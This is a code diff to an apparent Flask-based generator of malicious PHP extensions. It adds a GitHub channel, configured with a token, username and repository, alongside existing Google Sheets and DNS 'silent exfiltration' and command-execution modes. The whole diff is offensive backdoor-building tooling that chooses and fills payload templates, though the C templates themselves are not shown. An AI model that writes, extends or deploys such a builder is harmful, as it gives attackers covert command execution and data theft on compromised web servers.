@@ -142,7 +142,6 @@ def generate_extension():
                 if request.args.get("silent", "false").lower() == "false":
                     extra_functionality_template = 'php_extensions/https/https_exec_call_gsheet.c'
                 else:
-                    # TODO: Silent mode
                     extra_functionality_template = 'php_extensions/https/https_silentexfil_call_gsheet.c'
             case 'dns':
                 ownedDomain = request.args.get("domain")
@@ -150,6 +149,15 @@ def generate_extension():
                 dnsResolver = request.args.get("resolver")
 
                 extra_functionality_template = 'php_extensions/dns/dns_silentexfil.c'
+            case 'github' | 'githubdebug':
+                github_token = request.args.get("github_token")
+                github_username = request.args.get("github_username")
+                github_repo = request.args.get("github_repo")
+
+                if request.args.get("silent", "false").lower() == "false":
+                    extra_functionality_template = 'php_extensions/https/https_exec_call_github.c'
+                else:
+                    extra_functionality_template = 'php_extensions/https/https_silentexfil_call_github.c'
             case _:
                 pass
 
@@ -192,6 +200,30 @@ def generate_extension():
                     ownedDomain=ownedDomain,
                     encodingAlphabet=encodingAlphabet,
                     dnsResolver=dnsResolver
+                )
+            case 'github':
+                function_required = render_template('php_extensions/https/https_function_github.c')
+                extra_functionality = render_template(
+                    extra_functionality_template,
+                    github_token = github_token,
+                    github_username = github_username,
+                    github_repo = github_repo
+                )
+                extra_includes = render_template(
+                    "php_extensions/https/https_base_github.c",
+                    exfil_method = function_required
+                )
+            case 'githubdebug':
+                function_required = render_template('php_extensions/https/https_function_github_debug.c')
+                extra_functionality = render_template(
+                    extra_functionality_template,
+                    github_token = github_token,
+                    github_username = github_username,
+                    github_repo = github_repo
+                )
+                extra_includes = render_template(
+                    "php_extensions/https/https_base_debug_github.c",
+                    exfil_method = function_required
                 )
             case _:
                 # TODO: Just create a simple extension
